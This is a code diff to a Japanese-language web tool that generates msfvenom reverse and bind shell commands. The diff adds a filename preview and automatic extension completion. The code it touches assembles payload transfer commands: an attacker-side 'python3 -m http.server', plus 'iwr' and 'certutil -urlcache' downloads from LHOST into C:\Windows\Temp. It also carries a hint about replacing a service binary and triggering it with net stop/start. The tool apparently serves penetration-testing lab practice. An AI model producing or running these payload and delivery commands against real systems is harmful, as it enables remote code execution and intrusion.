@@ -30,6 +30,10 @@
     padding:14px;margin-bottom:16px}
   .hint{font-size:11.5px;color:var(--dim);margin-top:8px}
   .hint code{color:var(--cyan)}
+  .fname-preview{font-size:11px;margin-top:5px;min-height:14px;letter-spacing:.2px}
+  .fname-preview.dim{color:var(--dim)}
+  .fname-preview.add{color:var(--amber)}
+  .fname-preview.ok{color:var(--cyan)}
   .tabs{display:flex;gap:4px;flex-wrap:wrap;margin-bottom:0}
   .tab{background:transparent;border:1px solid var(--border);border-bottom:none;color:var(--dim);
     padding:8px 14px;border-radius:8px 8px 0 0;cursor:pointer;font-family:var(--mono);font-size:13px}
@@ -79,7 +83,7 @@
     <div class="row">
       <div class="field grow"><label>LHOST（自分のKali IP / tun0）</label><input id="lhost" placeholder="10.10.14.x" autocomplete="off"></div>
       <div class="field"><label>LPORT</label><input id="lport" value="4444" style="width:90px"></div>
-      <div class="field grow"><label>出力ファイル名 (-o)</label><input id="fname" placeholder="自動" autocomplete="off"></div>
+      <div class="field grow"><label>出力ファイル名 (-o)</label><input id="fname" placeholder="自動" autocomplete="off"><span class="fname-preview dim" id="fnamePreview"></span></div>
     </div>
     <div class="hint">tun0のIPは Kali で <code>ip a show tun0</code> → inet の値。bindシェルの時 LHOST は未使用（ターゲットの待受ポート＝LPORT）。</div>
   </div>
@@ -282,6 +286,12 @@
   ["lhost","lport","fname","badchars","iter"].forEach(function(id){
     $(id).addEventListener("input",function(){ persist(); render(); });
   });
+  // 拡張子なしで打ったら、フォーカスを外す時にフォーマット既定の拡張子を補完（ドット入りは尊重）
+  $("fname").addEventListener("blur",function(){
+    var v=esc(this.value);
+    if(v && v.indexOf('.')<0){ var e=defaultExt(); if(e){ this.value=v+'.'+e; } }
+    render();
+  });
   ["encoder","exitfunc"].forEach(function(id){ $(id).addEventListener("change",render); });
 
   // ---- payload name resolver ----
@@ -318,6 +328,20 @@
     if(f==="jsp(raw)") return "raw";
     return f;
   }
+  function defaultExt(){ var dn=defaultFname(); var i=dn.lastIndexOf('.'); return i>=0?dn.slice(i+1):''; }
+  function effectiveFname(){
+    var v=esc($("fname").value);
+    if(!v) return defaultFname();
+    if(v.indexOf('.')<0){ var e=defaultExt(); return e? v+'.'+e : v; }
+    return v;
+  }
+  function renderPreview(){
+    var v=esc($("fname").value), ext=defaultExt(), p=$("fnamePreview");
+    if(!p) return;
+    if(!v){ p.textContent="→ "+defaultFname()+"（自動）"; p.className="fname-preview dim"; }
+    else if(v.indexOf('.')<0 && ext){ p.textContent="→ "+v+"."+ext+"（拡張子を補完）"; p.className="fname-preview add"; }
+    else { p.textContent="→ "+v; p.className="fname-preview ok"; }
+  }
   function defaultFname(){
     var f=fmtFlag(), map={exe:"rev.exe","exe-service":"rev.exe",dll:"rev.dll",msi:"rev.msi",
       elf:"rev.elf","elf-so":"rev.so",raw:"payload.bin",aspx:"shell.aspx",asp:"shell.asp",
@@ -332,7 +356,7 @@
 
   function buildMsfvenom(){
     var s=state, pl=payloadName(), lh=esc($("lhost").value), lp=esc($("lport").value)||"4444";
-    var fn=esc($("fname").value)||defaultFname();
+    var fn=effectiveFname();
     var parts=["msfvenom","-p "+pl];
     if(s.dir!=="bind") parts.push("LHOST="+(lh||"<LHOST>"));
     parts.push("LPORT="+lp);
@@ -362,7 +386,7 @@
   }
 
   function buildTransfer(){
-    var lh=esc($("lhost").value)||"<LHOST>", fn=esc($("fname").value)||defaultFname();
+    var lh=esc($("lhost").value)||"<LHOST>", fn=effectiveFname();
     var kali="python3 -m http.server 80";
     var win="iwr http://"+lh+"/"+fn+" -OutFile C:\\Windows\\Temp\\"+fn+"\n"+
             "# or: certutil -urlcache -f http://"+lh+"/"+fn+" C:\\Windows\\Temp\\"+fn;
@@ -386,6 +410,7 @@
       html+='<div class="note warn">サービスバイナリ差し替え用。配置後 net stop/start &lt;service&gt; で発火。オリジナルは必ず .bak に退避。</div>';
     }
     $("out").innerHTML=html;
+    renderPreview();
     [].forEach.call($("out").querySelectorAll(".copy"),function(btn){
       btn.onclick=function(){
         var pre=btn.closest(".outcard").querySelector("[data-copy]");
